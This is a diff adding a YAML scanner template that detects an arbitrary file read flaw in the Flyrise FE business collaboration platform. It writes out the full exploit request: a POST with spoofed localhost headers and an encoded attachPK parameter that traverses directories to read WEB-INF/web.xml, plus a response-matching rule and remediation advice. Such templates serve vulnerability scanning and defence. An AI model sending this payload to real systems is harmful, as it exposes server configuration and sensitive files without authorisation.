@@ -1,0 +1,74 @@
+Checked: false
+Id: 0
+VulnIde: vuln-Tss-3171
+CVEId: ""
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: POST
+    Url: /servlet/webchat/attachment/1
+    Headers: |-
+      Content-Type: application/x-www-form-urlencoded
+      X-Forwarded-For: 127.0.0.1
+      X-Originating-IP: 127.0.0.1
+      X-Remote-Addr: 127.0.0.1
+      X-Remote-IP: 127.0.0.1
+    PostData: mailAttachment=1&attachPK=%2Fv8AMQAJAC8ACQAvAAkALwAJAC8ALgAuAC8ALgAuAC8ALgAuAC8AagBiAG8AcwBzAC8AdwBlAGIALwBmAGUALgB3AGEAcgAvAFcARQBCAC0ASQBOAEYALwB3AGUAYgAuAHgAbQBs
+    AdditionalParams: ""
+    Remark: 第1步：知识补全探测请求
+    ExecuteCondition: ""
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -1
+    Target: body
+    Condition: contains
+    Content: <?xml version
+    Logic: ""
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 65
+Author: TestSecScan
+CweId: CWE-22
+CvssScore: "7.5"
+Fingerprint: ""
+Lang:
+  - java
+Tags:
+  - file-read
+TagStatus: auto
+TagSource: auto
+CvssVector: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 飞企互联FE业务协作平台attachment任意文件读取漏洞
+    Description: |-
+      FE 办公协作平台是实现应用开发、运行、管理、维护的信息管理平台。飞企互联 FE 业务协作平台存在文件读取漏洞，攻击者可通过该漏洞读取系统重要文件获取大量敏感信息。
+      按预期响应特征判定：响应包含特征串「<?xml version」即判定。 依据：原文给出完整数据包：attachPK（UTF-16BE base64，解码为 1\t/1/1/1/1/../../jboss/web/fe.war/WEB-INF/web.xml 路径遍历）读取 web.xml，响应回显该文件内容（原文截图为web.xml源码），以 <?xml version 开头（文件内容签名+路径遍历）。
+      响应特征随版本/部署变化时漏报；命中后建议人工复核确认。
+    Solution: 对文件路径参数做白名单校验并规范化（拒绝 `..`）；限制可读目录；最小权限运行。
+    AffectedProducts: app.name=="飞企互联 FE 6.0+"app.name=="飞企互联 FE" - 登录页面
+  en:
+    Name: Flyrise FE Arbitrary File Read
+    Description: |-
+      Judged by expected response signature: "<?xml version".
+      Misses when the response signature changes by version; review after a hit.
+    Solution: Whitelist-validate and normalize file path parameters (reject `..`); restrict readable directories; run with least privilege.
+    AffectedProducts: Flyrise FE
+PocType: yaml
+AddTime: 2026-11-01T00:00:00+08:00
+References: https://www.yuque.com/xiaokp7/ocvun2/ro7z20wk8r89iycd
+TestConfig:
+  RequestSource: ""
+  ForceHttps: false
+  EngineNode: ""
+  RequestData: ""
+  ResponseData: ""
+PocNum: 1
+SearchText: ""
+Hash: ""
+Vip: 0
